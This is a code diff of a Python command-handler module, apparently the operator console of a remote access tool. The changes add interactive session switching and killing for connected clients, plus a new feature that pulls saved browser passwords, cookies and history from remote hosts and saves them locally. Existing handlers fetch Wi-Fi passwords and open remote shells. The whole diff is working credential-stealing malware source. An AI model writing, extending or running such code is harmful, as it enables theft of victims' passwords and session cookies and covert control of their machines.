@@ -1,5 +1,6 @@
 import json
 import os
+import pathlib
 import select
 import socket
 import sys
@@ -8,10 +9,13 @@ import threading
 import tty
 from typing import TYPE_CHECKING, List, Optional
 
+import questionary
 from werkzeug.utils import secure_filename
 
 from ..core.logger import log
+from ..utils.browser_args import BrowserCommandOptions, parse_browser_command
 from ..utils.commands import ALL_COMMAND_GROUPS, CommandID
+from ..utils.prompts import checkbox_prompt, confirm_prompt, select_prompt, text_prompt
 
 if TYPE_CHECKING:
     from ..core.server import Server
@@ -61,7 +65,7 @@ def print_help() -> None:
 
 
 # Handler functions
-def handle_server_only(
+async def handle_server_only(
     server: "Server",
     command: str,
     client: Optional[socket.socket],
@@ -93,6 +97,7 @@ def handle_server_only(
             return True
 
     elif lc == CommandID.SESSIONS:
+        server.prune_dead_sessions()
         if not server.clients:
             log("No active clients connected.", severity="warning")
             return True
@@ -105,10 +110,26 @@ def handle_server_only(
             )
         return True
 
-    elif lc.startswith(CommandID.SESSION + " "):
+    elif lc.startswith(CommandID.SESSION):
+        server.prune_dead_sessions()
         sid = command[len(CommandID.SESSION) + 1 :].strip()
+        if not sid:
+            if not server.clients:
+                log("No active clients connected.", severity="warning")
+                return True
+            choices = [
+                questionary.Choice(
+                    title=f"[{sid}] {ctx['username']}@{ctx['hostname']}", value=sid
+                )
+                for sid, ctx in server.clients.items()
+            ]
+            sid = await select_prompt("Select session to switch to:", choices)
+            if not sid:
+                return True
+
         if sid in server.clients:
             server.active_session_id = sid
+            log(f"Switched to session {sid}", severity="success")
         else:
             log(f"Session '{sid}' not found.", severity="error")
         return True
@@ -117,26 +138,55 @@ def handle_server_only(
         lc == CommandID.CLOSE
         or lc.startswith(CommandID.CLOSE + " ")
         or lc.startswith(CommandID.KILL + " ")
+        or lc == CommandID.KILL
     ):
         parts = command.split(" ", 1)
         base_cmd = parts[0].lstrip(":")
         target_sid = parts[1].strip() if len(parts) > 1 else None
 
         if base_cmd == CommandID.KILL:
+            server.prune_dead_sessions()
             if not target_sid:
-                log("Usage: :kill <id>", severity="error")
+                if not server.clients:
+                    log("No active clients connected.", severity="warning")
+                    return True
+                choices = [
+                    questionary.Choice(
+                        title=f"[{sid}] {ctx['username']}@{ctx['hostname']}", value=sid
+                    )
+                    for sid, ctx in server.clients.items()
+                ]
+                selected_sids = await checkbox_prompt(
+                    "Select sessions to kill:", choices
+                )
+                if not selected_sids:
+                    return True
+
+                if await confirm_prompt(
+                    f"Are you sure you want to kill sessions: {', '.join(selected_sids)}?"
+                ):
+                    for sid in selected_sids:
+                        target_sock = server.clients[sid]["socket"]
+                        server.send_json(
+                            target_sock, {"type": "command", "content": "close_signal"}
+                        )
+                        server.close(target_sock)
+                        del server.clients[sid]
+                        if server.active_session_id == sid:
+                            server.active_session_id = None
+                    log(
+                        f"Sessions {', '.join(selected_sids)} terminated.",
+                        severity="success",
+                    )
                 return True
 
         if target_sid:
             if target_sid not in server.clients:
                 log(f"Session '{target_sid}' not found.", severity="error")
                 return True
-            confirmation = (
-                input(f"Are you sure you want to kill session {target_sid}? [Y/n] ")
-                .strip()
-                .lower()
-            )
-            if confirmation not in ("y", "yes", ""):
+            if not await confirm_prompt(
+                f"Are you sure you want to kill session {target_sid}?"
+            ):
                 return True
             target_sock = server.clients[target_sid]["socket"]
             server.send_json(
@@ -150,22 +200,15 @@ def handle_server_only(
             return True
         else:
             # Terminate all
-            confirmation = (
-                input(
-                    "Are you sure you want to close ALL sessions and shutdown the server? [Y/n] "
-                )
-                .strip()
-                .lower()
-            )
-            if confirmation not in ("y", "yes", ""):
+            if not await confirm_prompt(
+                "Are you sure you want to close ALL sessions and shutdown the server?"
+            ):
                 return True
             for sid, ctx in list(server.clients.items()):
                 server.send_json(
                     ctx["socket"], {"type": "command", "content": "close_signal"}
                 )
-                server.close(ctx["socket"])
-            server.clients.clear()
-            server.socket.close()
+            server.shutdown()
             raise SystemExit(0)
 
     elif lc.startswith(CommandID.ECHO):
@@ -196,7 +239,7 @@ def handle_server_only(
     return None
 
 
-def handle_client_specific(
+async def handle_client_specific(
     server: "Server",
     client: socket.socket,
     command: str,
@@ -204,60 +247,199 @@ def handle_client_specific(
     lc = command.lower()
 
     if lc in (CommandID.PWD, CommandID.CD):
-        server.send_json(client, {"type": "command", "content": CommandID.PWD})
+        if not server.send_json(client, {"type": "command", "content": CommandID.PWD}):
+            server.drop_session(client)
+            return True
         response = server.read_json(client)
-        msg = server.print_response(response)
-        if msg:
-            server._current_dir = msg  # type: ignore
+        if not response:
+            server.drop_session(client)
+            return True
+        msg = server.print_response(response, show_output=(lc == CommandID.PWD))
+        if (
+            msg
+            and server.active_session_id
+            and server.active_session_id in server.clients
+        ):
+            server.clients[server.active_session_id]["pwd"] = msg.strip()
 
     elif lc.startswith(CommandID.CD + " "):
-        server.send_json(client, {"type": "command", "content": command})
+        if not server.send_json(client, {"type": "command", "content": command}):
+            server.drop_session(client)
+            return True
         response = server.read_json(client)
+        if not response:
+            server.drop_session(client)
+            return True
         msg = server.print_response(response, show_output=False)
-        if msg:
-            server._current_dir = msg  # type: ignore
+        if (
+            msg
+            and server.active_session_id
+            and server.active_session_id in server.clients
+        ):
+            server.clients[server.active_session_id]["pwd"] = msg.strip()
 
     return None
 
 
-def handle_app_specific(
+async def _save_browser_data(
+    server: "Server",
+    client: socket.socket,
+    command: str,
+    data_type: str,
+    output_path: Optional[str] = None,
+) -> Optional[bool]:
+    """Internal helper to fetch and save browser data."""
+    if not server.send_json(client, {"type": "command", "content": command}):
+        server.drop_session(client)
+        return True
+    response = server.read_json(client)
+
+    if not response:
+        server.drop_session(client)
+        return True
+
+    content = str(response.get("content", ""))
+    status = response.get("status", "success")
+
+    if status == "error":
+        log(content, severity="error")
+        return True
+
+    # Saving logic
+    default_filename = f"browser_{data_type}.json"
+    if output_path is not None:
+        user_path = output_path.strip()
+    else:
+        user_path = (
+            await text_prompt(
+                f"Where do you want to save the {data_type}?", default=default_filename
+            )
+        ).strip()
+
+    if not user_path:
+        return True
+
+    path = pathlib.Path(user_path)
+    directory = path.parent
+    filename = path.name
+
+    safe_filename = secure_filename(filename)
+    if not safe_filename:
+        log(f"Invalid output filename: '{user_path}'", severity="error")
+        return True
+
+    if directory:
+        directory.mkdir(parents=True, exist_ok=True)
+
+    full_path = directory / safe_filename
+
+    if output_path is None and full_path.exists():
+        if not await confirm_prompt(
+            f"The file {full_path} already exists. Do you want to overwrite?",
+            default=False,
+        ):
+            return True
+
+    with open(full_path, "w", encoding="utf-8") as file:
+        try:
+            parsed_content = json.loads(content)
+            json.dump(parsed_content, file, indent=4)
+        except json.JSONDecodeError:
+            file.write(content)
+
+    log(f"Data saved to {full_path}", severity="success")
+    return True
+
+
+async def handle_browser_data(
+    server: "Server",
+    client: socket.socket,
+    options: Optional[BrowserCommandOptions] = None,
+) -> Optional[bool]:
+    """Interactively select what browser data to fetch."""
+    choices = [
+        questionary.Choice("Fetch Saved Password(s)", value="passwords"),
+        questionary.Choice("Fetch Browser History", value="history"),
+        questionary.Choice("Fetch Browser Cookies", value="cookies"),
+        questionary.Choice("Fetch All (Password, History, and Cookie)", value="all"),
+    ]
+
+    selected = await select_prompt("Select browser data to extract:", choices)
+    if not selected:
+        return True
+
+    # Map selection to client-side sub-commands
+    command_map = {
+        "passwords": CommandID.GET_PASSWORDS,
+        "history": CommandID.GET_HISTORY,
+        "cookies": CommandID.GET_COOKIES,
+        "all": CommandID.GET_BROWSER_ALL,
+    }
+
+    target_cmd = (
+        options.to_client_command(override_base=command_map[selected])
+        if options
+        else str(command_map[selected].value)
+    )
+    return await _save_browser_data(
+        server,
+        client,
+        target_cmd,
+        selected,
+        output_path=options.output if options else None,
+    )
+
+
+async def handle_app_specific(
     server: "Server",
     client: socket.socket,
     command: str,
 ) -> Optional[bool]:
-    server.send_json(client, {"type": "command", "content": command})
+    browser_commands = {
+        CommandID.GET_BROWSER_DATA.value: None,
+        CommandID.GET_PASSWORDS.value: "passwords",
+        CommandID.GET_HISTORY.value: "history",
+        CommandID.GET_COOKIES.value: "cookies",
+        CommandID.GET_BROWSER_ALL.value: "all",
+    }
+
+    cmd_base = command.strip().split(" ", 1)[0]
+    if cmd_base in browser_commands:
+        try:
+            options = parse_browser_command(command)
+        except ValueError as e:
+            log(f"Invalid command flags: {e}", severity="error")
+            return True
+
+        data_type = browser_commands[cmd_base]
+        if data_type is None:
+            return await handle_browser_data(server, client, options)
+        return await _save_browser_data(
+            server,
+            client,
+            options.to_client_command(),
+            data_type,
+            output_path=options.output,
+        )
+
+    if not server.send_json(client, {"type": "command", "content": command}):
+        server.drop_session(client)
+        return True
     response = server.read_json(client)
 
     if not response:
-        return None
+        server.drop_session(client)
+        return True
 
     content = str(response.get("content", ""))
 
-    if command == CommandID.GET_PASSWORDS:
-        input_text = input("\033[1;36mFilename >> ")
-        filename, ext = os.path.splitext(input_text.strip())
-        fullname = secure_filename(filename + (ext if ext else ".json"))
-
-        if os.path.exists(fullname):
-            log("File already exists. Overwrite?", severity="warning")
-            if input("\033[1;31mY/n: ").lower() in ("n", "no"):
-                return None
-
-        with open(fullname, "w") as f:
-            try:
-                json.dump(json.loads(content), f, indent=4)
-            except json.JSONDecodeError:
-                f.write(content)
-
-        log(f"Password(s) saved to {fullname}", severity="success")
-
-    elif command in (CommandID.LIST_WIFI,) or command.startswith(CommandID.GET_WIFI):
+    if command in (CommandID.LIST_WIFI,) or command.startswith(CommandID.GET_WIFI):
         sys.stdout.write(content + "\n")
 
     return None
 
 
-def handle_universal(
+async def handle_universal(
     server: "Server",
     client: socket.socket,
     command: str,
@@ -368,6 +550,7 @@ def handle_pty_session(
             packet = server.read_json(client)
             if not packet:
                 stop_event.set()
+                server.drop_session(client)
                 break
 
             pkt_type = packet.get("type", "")
@@ -409,11 +592,14 @@ def handle_other(
     command: str,
 ) -> Optional[bool]:
     """Fallback for unknown commands."""
-    server.send_json(client, {"type": "command", "content": command})
+    if not server.send_json(client, {"type": "command", "content": command}):
+        server.drop_session(client)
+        return True
     response = server.read_json(client)
 
     if not response:
-        return None
+        server.drop_session(client)
+        return True
 
     server.print_response(response, show_output=True)
     return True
